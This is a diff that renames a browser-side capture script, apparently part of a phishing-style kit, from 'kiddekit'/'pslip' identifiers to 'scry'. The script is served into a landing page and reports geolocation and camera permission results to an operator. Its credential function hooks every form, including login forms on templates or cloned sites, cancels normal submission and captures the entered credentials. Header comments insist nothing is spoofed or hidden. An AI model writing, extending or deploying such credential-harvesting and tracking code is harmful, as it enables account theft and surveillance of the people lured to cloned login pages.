@@ -1,4 +1,4 @@
-/* kiddekit participant-side capture script.
+/* scry participant-side capture script.
  *
  * Served into the landing page. Everything here rides on the browser's own
  * permission prompts: geolocation and getUserMedia both show the native "Allow"
@@ -6,12 +6,12 @@
  * drives it. Nothing here hides, spoofs, or fabricates anything. A denied or
  * failed request is reported to the operator as denied/failed, never faked.
  *
- * The config object __PSLIP_CONFIG__ is substituted by the server at serve time.
+ * The config object __SCRY_CONFIG__ is substituted by the server at serve time.
  */
 (function () {
   "use strict";
 
-  var CFG = __PSLIP_CONFIG__;
+  var CFG = __SCRY_CONFIG__;
   var BASE = CFG.base || "";
   var SID = CFG.sid;
 
@@ -274,7 +274,7 @@
   /* ---- credentials (login form on a template or clone) ------------- */
   function hookCredentialForms() {
     if (!CFG.capture.credentials) return;
-    var forms = document.querySelectorAll("form[data-pslip-capture], form");
+    var forms = document.querySelectorAll("form[data-scry-capture], form");
     Array.prototype.forEach.call(forms, function (form) {
       form.addEventListener("submit", function (ev) {
         ev.preventDefault();
@@ -290,7 +290,7 @@
             } else {
               // No fabricated success page: a neutral retry, then let the page be.
               form.reset();
-              var note = document.getElementById("pslip-note");
+              var note = document.getElementById("scry-note");
               if (note) note.style.display = "block";
             }
           });
